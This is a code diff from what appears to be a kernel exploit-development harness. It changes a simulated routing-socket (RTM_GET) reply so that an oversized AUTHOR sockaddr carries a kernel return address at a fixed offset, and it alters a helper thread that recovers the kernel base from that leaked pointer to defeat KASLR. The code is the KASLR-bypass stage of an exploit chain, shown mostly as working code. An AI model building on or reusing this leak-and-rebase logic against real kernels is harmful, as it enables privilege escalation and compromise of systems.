@@ -260,19 +260,24 @@ static void phase4_sigill_handler(int sig, siginfo_t *si, void *ctx) {
                 /* Populate RTM response with simulated KASLR leak data */
                 if (rdx == 0x1EF && g_rtmsg2_ret_rva && rsi >= N_BASE) {
                     uint8_t *buf = (uint8_t *)rsi;
-                    /* Echo back the RTM header the chain wrote */
                     struct { uint16_t msglen; uint8_t version, type; } *hdr =
                         (void *)buf;
-                    hdr->msglen = 0x1EF;
+                    hdr->msglen = 0x1C8;
                     hdr->version = 5;
                     hdr->type = 4; /* RTM_GET */
-                    /* Place kernel pointer at the leak offset:
-                       author_start = msglen - 0x98 - 0x58 = 0xFF
-                       leak_off = author_start + 0xa8 = 0x1A7 */
+                    /* Realistic sockaddr layout matching real HW (mask 0x47):
+                       DST(0x10) + GATEWAY(0x10) + NETMASK(0x10) + AUTHOR(0xFF)
+                       at offsets 0x98, 0xA8, 0xB8, 0xC8 */
+                    *(int32_t *)(buf + 0x0C) = 0x47;
+                    /* sockaddr_in6 stubs: sa_len=0x10 for DST/GW/NETMASK */
+                    buf[0x98] = 0x10; buf[0x99] = 0x1C; /* AF_INET6 */
+                    buf[0xA8] = 0x10; buf[0xA9] = 0x1C;
+                    buf[0xB8] = 0x10; buf[0xB9] = 0x1C;
+                    /* AUTHOR: sa_len=0xFF, place kernel pointer at +0xB8
+                       (absolute offset 0xC8+0xB8 = 0x180, matching real HW) */
+                    buf[0xC8] = 0xFF; buf[0xC9] = 0;
                     uint64_t fake_ret = g_sim_kernel_base + g_rtmsg2_ret_rva;
-                    memcpy(buf + 0x1A7, &fake_ret, 8);
-                    /* Also set rtm_addrs so the parser recognizes the response */
-                    *(int32_t *)(buf + 0x0C) = 0x41; /* RTA_DST | RTA_AUTHOR */
+                    memcpy(buf + 0x180, &fake_ret, 8);
                     if (g_verbose)
                         fprintf(stderr, "  [SYSCALL] read(fd=%lu) → RTM with rtmsg2_ret=0x%lx (kbase=0x%lx)\n",
                                 rdi, fake_ret, g_sim_kernel_base);
@@ -629,9 +634,9 @@ static void *tcp_helper_thread(void *arg) {
                         uint64_t rtmsg2_ret;
                         memcpy(&rtmsg2_ret, leak_buf + leak_off, 8);
                         uint64_t kbase = rtmsg2_ret - ha->rtmsg2_ret_rva;
-                        int valid = (kbase > 0xFFFFFFFF80000000ULL &&
-                                     kbase < 0xFFFFFFFFFF000000ULL &&
-                                     (kbase & 0x1FFFFF) == 0);
+                        int valid = (kbase >= 0xFFFFFFFF80000000ULL &&
+                                     kbase <= 0xFFFFFFFFFFFFC000ULL &&
+                                     (kbase & 0x3FFF) == 0);
                         fprintf(stderr, "  [TCP-helper] KASLR: rtmsg2_ret=0x%lx → kbase=0x%lx%s\n",
                                 rtmsg2_ret, kbase, valid ? " ✓" : " BAD");
                     }
